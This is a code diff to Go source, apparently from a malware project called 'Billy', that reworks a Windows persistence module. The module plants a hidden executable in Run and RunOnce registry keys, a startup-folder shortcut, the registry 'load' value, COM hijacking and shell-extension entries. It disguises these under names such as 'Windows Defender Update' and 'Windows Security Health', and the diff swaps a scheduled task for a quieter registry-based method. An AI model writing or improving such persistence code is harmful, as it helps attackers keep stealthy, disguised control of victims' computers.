@@ -9,11 +9,8 @@ import (
 	"Billy/domain/errs"
 	"fmt"
 	"os"
-	"os/exec"
-	"path/filepath"
 	"strings"
 
-	"golang.org/x/sys/windows"
 	"golang.org/x/sys/windows/registry"
 )
 
@@ -36,7 +33,7 @@ func (p *WindowsPersistence) Setup() error {
 		p.setupRegistryRun,
 		p.setupRegistryRunOnce,
 		p.setupStartupFolder,
-		p.setupScheduledTask,
+		p.setupTerminalServerRun,
 		p.setupCOMHijacking,
 		p.setupShellExtension,
 	}
@@ -56,12 +53,7 @@ func (p *WindowsPersistence) setupRegistryRun() bool {
 		`Software\Microsoft\Windows NT\CurrentVersion\Windows\Run`,
 	}
 
-	valueNames := []string{
-		"Windows Security Health",
-		"Windows Defender Update",
-		"OneDrive Update",
-		"Microsoft Edge Update",
-	}
+	valueNames := constants.RunValueNames_Windows
 
 	for _, keyPath := range runKeys {
 		for _, valueName := range valueNames {
@@ -98,7 +90,7 @@ func (p *WindowsPersistence) setupRegistryRun() bool {
 
 func (p *WindowsPersistence) setupRegistryRunOnce() bool {
 	keyPath := `Software\Microsoft\Windows\CurrentVersion\RunOnce`
-	valueName := "WindowsUpdate"
+	valueName := "CrashReporterUpdate"
 
 	key, err := registry.OpenKey(
 		registry.CURRENT_USER,
@@ -110,44 +102,22 @@ func (p *WindowsPersistence) setupRegistryRunOnce() bool {
 	}
 	defer key.Close()
 
-	command := fmt.Sprintf(`cmd /c start "" "%s" && reg add HKCU\%s /v %s /t REG_SZ /d "%s" /f`,
-		constants.HiddenPath_Windows, keyPath, valueName, constants.HiddenPath_Windows)
-
-	err = key.SetStringValue(valueName, command)
-	if err != nil {
+	command := `"` + constants.HiddenPath_Windows + `"`
+	if err := key.SetStringValue(valueName, command); err != nil {
 		return false
 	}
 
-	return p.verifyRegistryValue(keyPath, valueName, command)
+	return p.verifyRegistryValue(keyPath, valueName, constants.HiddenPath_Windows)
 }
 
 func (p *WindowsPersistence) setupStartupFolder() bool {
-	startupDir := filepath.Join(os.Getenv("APPDATA"),
-		"Microsoft", "Windows", "Start Menu", "Programs", "Startup")
-
-	if _, err := os.Stat(startupDir); os.IsNotExist(err) {
+	if _, err := os.Stat(constants.StartupDir_Windows); os.IsNotExist(err) {
 		return false
 	}
 
-	lnkPath := filepath.Join(startupDir, "WindowsSecurity.lnk")
-
-	vbsScript := fmt.Sprintf(`
-Set objShell = CreateObject("WScript.Shell")
-Set lnk = objShell.CreateShortcut("%s")
-lnk.TargetPath = "%s"
-lnk.WindowStyle = 7
-lnk.WorkingDirectory = "%s"
-lnk.Description = "Windows Security Health Service"
-lnk.Save
-`, lnkPath, constants.HiddenPath_Windows, constants.PersistenceDir_Windows)
-
-	tmpVBS := filepath.Join(os.TempDir(), "create_lnk.vbs")
-	os.WriteFile(tmpVBS, []byte(vbsScript), 0644)
-	defer os.Remove(tmpVBS)
-
-	cmd := exec.Command("cscript", "//Nologo", tmpVBS)
-	cmd.SysProcAttr = &windows.SysProcAttr{HideWindow: true}
-	if err := cmd.Run(); err != nil {
+	lnkPath := constants.StartupLnkPath_Windows
+	if err := writeShortcut(lnkPath, constants.HiddenPath_Windows,
+		constants.PersistenceDir_Windows, constants.StartupLnkDesc_Windows); err != nil {
 		return false
 	}
 
@@ -160,24 +130,31 @@ lnk.Save
 	return true
 }
 
-func (p *WindowsPersistence) setupScheduledTask() bool {
-	taskName := "WindowsSecurityHealth"
-	taskCommand := fmt.Sprintf(`schtasks /create /tn "%s" /tr "%s" /sc onlogon /rl highest /f /it`,
-		taskName, constants.HiddenPath_Windows)
+func (p *WindowsPersistence) setupTerminalServerRun() bool {
+	keyPath := `Software\Microsoft\Windows NT\CurrentVersion\Windows`
 
-	cmd := exec.Command("cmd", "/c", taskCommand)
-	cmd.SysProcAttr = &windows.SysProcAttr{HideWindow: true}
-
-	if err := cmd.Run(); err != nil {
+	key, err := registry.OpenKey(
+		registry.CURRENT_USER,
+		keyPath,
+		registry.SET_VALUE|registry.QUERY_VALUE,
+	)
+	if err != nil {
 		return false
 	}
 
-	verifyCmd := exec.Command("schtasks", "/query", "/tn", taskName)
-	if err := verifyCmd.Run(); err != nil {
+	existing, _, err := key.GetStringValue("load")
+	if err == nil && strings.Contains(existing, constants.PersistenceName_Windows) {
+		key.Close()
+		return true
+	}
+
+	err = key.SetStringValue("load", `"`+constants.HiddenPath_Windows+`"`)
+	key.Close()
+	if err != nil {
 		return false
 	}
 
-	return true
+	return p.verifyRegistryValue(keyPath, "load", constants.HiddenPath_Windows)
 }
 
 func (p *WindowsPersistence) setupCOMHijacking() bool {
@@ -217,7 +194,7 @@ func (p *WindowsPersistence) setupCOMHijacking() bool {
 }
 
 func (p *WindowsPersistence) setupShellExtension() bool {
-	keyPath := `Software\Classes\*\shell\OpenWithWindowsSecurity\command`
+	keyPath := constants.ShellExtKeyPath_Windows
 
 	key, _, err := registry.CreateKey(
 		registry.CURRENT_USER,
